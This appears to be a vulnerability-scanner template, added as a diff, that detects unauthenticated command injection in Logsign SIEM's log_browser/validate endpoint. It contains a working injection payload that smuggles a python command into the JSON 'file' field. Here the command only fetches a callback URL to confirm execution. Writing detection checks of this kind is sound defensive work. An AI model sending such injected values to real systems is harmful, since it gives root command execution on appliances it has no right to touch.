@@ -1,0 +1,117 @@
+# Logsign (SIEM) — unauthenticated command injection in /api/log_browser/validate
+#
+# The `file` field of POST /api/log_browser/validate (JSON) is placed inside a double-quoted shell
+# command by the Logsign web service, which does not require a login for that endpoint, so
+# `logsign.raw" quit 2>&1 |python -c "<code>" #` runs <code> as root (Metasploit logsign_exec.rb,
+# pentest.blog "Unexpected Journey #3").
+#
+# Detection:
+#  1. QoD 70 (any scan): POST {"file":"<random letters>.raw"}: the endpoint answers
+#     {"message": "success", "success": true} without a login. This is the reference check; it shows
+#     the unauthenticated, injectable endpoint but does not run code.
+#  2. QoD 97 (OOB scans, INTRUSIVE, BENIGN): the same request with the file value
+#     logsign.raw" quit 2>&1 |python -c "import urllib.request as u;u.urlopen('<noctis callback URL>')" #
+#     makes a vulnerable server fetch the callback URL; the callback proves command execution (the
+#     only thing run is an HTTP GET of the noctis callback URL). Only sent after check 1 succeeded.
+#
+# No CVE is attributed here (the 2017 flaw is reported under several ZDI identifiers that cannot be
+# told apart from the outside).
+#
+# Source: OpenVAS/Greenbone NVT 2017/gb_logsign_rce_vuln.nasl (GPL-2.0-only).
+uid: 1a1a963f-0090-4fe1-b391-ac94c820f311
+name: "Logsign unauthenticated command injection in log_browser/validate"
+description: |
+  Logsign SIEM exposes /api/log_browser/validate without authentication and builds a shell command
+  from its file parameter, so a request can run commands as root on the appliance.
+
+  The test posts a random "<letters>.raw" file name; a vulnerable-looking install answers
+  {"message": "success", "success": true} without a login, which is reported at a lower confidence.
+  When out-of-band callbacks are enabled, it then posts a file value that makes the injected command
+  fetch the noctis callback URL; the callback proves that the command ran (high confidence). Nothing is
+  written to the target.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [logsign, siem, command-injection, rce, unauthenticated, oob, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://pentest.blog/unexpected-journey-3-visiting-another-siem-and-uncovering-pre-auth-privileged-remote-code-execution/"
+  # OpenVAS/Greenbone NASL 2017/gb_logsign_rce_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    store_as: g
+    code: |
+      #{ name: rand_str(15) }
+
+  - id: init-chk
+    action: set_var
+    var_name: chk
+    var_value: {status: 0, body: ""}
+
+  - id: validate
+    action: http_request
+    method: POST
+    path: "/api/log_browser/validate"
+    headers:
+      Content-Type: "application/json"
+    body: '{"file":"{{g.name}}.raw"}'
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: chk
+
+  - id: chk-ok
+    action: script
+    store_as: reachable
+    condition: "chk.status > 0"
+    code: |
+      let b = if type_of(chk.body) == "string" { chk.body } else { "" };
+      chk.status == 200 && stridx(b, "{\"message\": \"success\", \"success\": true}") >= 0
+
+  - id: inject
+    action: http_request
+    method: POST
+    path: "/api/log_browser/validate"
+    headers:
+      Content-Type: "application/json"
+    body: '{"file":"logsign.raw\" quit 2>&1 |python -c \"import urllib.request as u;u.urlopen(\u0027{{oob_url}}\u0027)\" #"}'
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    condition: "chk.status > 0 && reachable && oob_enabled"
+
+  - id: wait-callback
+    action: wait_oob
+    oob_timeout_secs: 20
+    condition: "chk.status > 0 && reachable && oob_enabled"
+    on_success:
+      finding:
+        title: "Logsign command injection confirmed by callback"
+        description: "A file value with an injected python command posted to /api/log_browser/validate without authentication made the Logsign server fetch the noctis callback URL, so anyone who can reach the web interface runs commands on the appliance as root."
+        remediation: "Update Logsign to a release that fixes the log_browser validation and restrict access to its management interface."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "OOB callback received after POST /api/log_browser/validate with an injected command"
+      stop: true
+
+  - id: report-check
+    action: match
+    source: reachable
+    pattern: "^true$"
+    condition: "chk.status > 0"
+    on_match:
+      finding:
+        title: "Logsign log_browser/validate reachable without authentication"
+        description: "POST /api/log_browser/validate answered {\"message\": \"success\", \"success\": true} for a random file name without a login. This endpoint builds a shell command from the file value, so affected Logsign versions allow unauthenticated command injection as root."
+        remediation: "Update Logsign to a release that fixes the log_browser validation and restrict access to its management interface."
+        confidence_delta: 0.40
+        qod: 70
+        evidence: "POST /api/log_browser/validate with {\"file\":\"{{g.name}}.raw\"} returned the success reply without authentication"
+      stop: true
